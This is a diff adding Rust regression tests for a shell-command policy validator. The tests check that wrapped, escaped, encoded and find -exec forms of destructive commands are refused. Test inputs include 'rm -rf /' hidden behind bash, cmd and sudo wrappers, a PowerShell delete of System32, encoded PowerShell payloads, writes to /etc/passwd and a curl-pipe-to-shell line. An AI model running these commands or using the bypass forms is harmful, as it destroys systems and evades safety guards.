@@ -423,9 +423,134 @@ mod bypass_tests {
         let deep_ok = "(".repeat(8) + "echo hi" + &")".repeat(8);
         assert!(validate(&deep_ok).is_ok());
         let very_deep = "(".repeat(2000) + "echo hi" + &")".repeat(2000);
-        let r1 = validate(&very_deep).is_ok();
-        let r2 = validate(&very_deep).is_err();
-        assert!(r1 || r2);
+        // Depth beyond the analysis cap fails closed: an unbounded group
+        // bomb is refused, never silently accepted un-inspected.
+        assert!(matches!(
+            validate(&very_deep),
+            Err(ShellPolicyError::ProhibitedPattern(_))
+        ));
+    }
+}
+
+// ---------------------------------------------------------------------------
+// Wrapper-unwrap hardening regression tests
+// ---------------------------------------------------------------------------
+
+#[cfg(test)]
+mod wrapper_hardening_tests {
+    use super::*;
+
+    #[test]
+    fn wrapper_flags_are_parsed_through_to_the_payload() {
+        // `-x -c`, `--rcfile … -c`, and `/k` must all reach the payload.
+        assert!(matches!(
+            validate("bash -x -c 'rm -rf /'"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        assert!(matches!(
+            validate("bash --rcfile /dev/null -c 'rm -rf /'"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        assert!(matches!(
+            validate("cmd /k rm -rf /"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        assert!(matches!(
+            validate("bash -lc 'rm -rf /'"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        assert!(matches!(
+            validate("powershell -Command Remove-Item C:\\Windows\\System32 -Recurse -Force"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+    }
+
+    #[test]
+    fn unrecognized_wrapper_flags_fail_closed() {
+        // An unrecognized flag (`--rcfile`) fails the unwrap closed, but the
+        // fail-closed re-scan still sees the `-c` payload beneath it.
+        assert!(matches!(
+            validate("bash --rcfile /dev/null -c 'rm -rf /'"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        // A bare wrapper with no inspectable payload also fails closed.
+        assert!(matches!(
+            validate("sh"),
+            Err(ShellPolicyError::ProhibitedPattern(_))
+        ));
+        // A wrapper whose flags hide no `-c` payload fails closed as well.
+        assert!(matches!(
+            validate("bash --profile /dev/null"),
+            Err(ShellPolicyError::ProhibitedPattern(_))
+        ));
+    }
+
+    #[test]
+    fn powershell_encoded_command_is_refused() {
+        for cmd in [
+            "powershell -EncodedCommand Um4gLXJmIC8=",
+            "pwsh -enc UwBtACAALQByAGYAIAAv",
+            "pwsh -e UwBtACAALQByAGYAIAAv",
+        ] {
+            assert!(
+                matches!(validate(cmd), Err(ShellPolicyError::ProhibitedPattern(_))),
+                "encoded payload must be refused: {cmd}"
+            );
+        }
+    }
+
+    #[test]
+    fn wrapper_segment_redirections_stay_scanned() {
+        // The unwrapped payload must not shield the surrounding segment's
+        // redirection target.
+        for cmd in [
+            "bash -c 'echo x' > /etc/passwd",
+            "sh -c 'echo x' >> /etc/hosts",
+            "bash -c 'echo x' >/usr/lib/evil",
+        ] {
+            assert!(
+                matches!(validate(cmd), Err(ShellPolicyError::ProtectedRoot(_, _))),
+                "redirect target must be blocked: {cmd}"
+            );
+        }
+        // A benign wrapper redirect into the workspace stays allowed.
+        assert!(validate("bash -c 'echo x' > out.txt").is_ok());
+    }
+
+    #[test]
+    fn escaped_command_names_cannot_bypass_rules() {
+        // Leading backslashes quote the command name in POSIX shells: the
+        // policy must resolve the same command underneath.
+        assert!(matches!(
+            validate("\\rm -rf /"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        assert!(matches!(
+            validate("\\sudo rm -rf /"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        assert!(matches!(
+            validate("\\nohup sleep 30"),
+            Err(ShellPolicyError::DetachedProcess(_))
+        ));
+    }
+
+    #[test]
+    fn find_exec_payloads_are_scanned() {
+        assert!(matches!(
+            validate("find . -exec rm -rf {} \\;"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        assert!(matches!(
+            validate("find . -execdir rm -rf / \\;"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        assert!(matches!(
+            validate("find . -ok rm -rf / \\;"),
+            Err(ShellPolicyError::ProtectedRoot(_, _))
+        ));
+        // A benign exec payload stays allowed.
+        assert!(validate("find . -exec wc -l {} \\;").is_ok());
     }
 }
 
@@ -455,7 +580,15 @@ mod pipe_tests {
 
     #[test]
     fn pipe_downstream_shell_split() {
-        assert!(validate("curl http://x | sh").is_ok());
+        // A pipe into a shell wrapper with no `-c` payload cannot be
+        // unwrapped: fail closed instead of passing the segment through.
+        assert!(matches!(
+            validate("curl http://x | sh"),
+            Err(ShellPolicyError::ProhibitedPattern(_))
+        ));
+        // An unwrap-able wrapper payload is scanned recursively and passes
+        // when the payload itself is benign.
+        assert!(validate("curl http://x | sh -c 'cat -'").is_ok());
     }
 
     #[test]
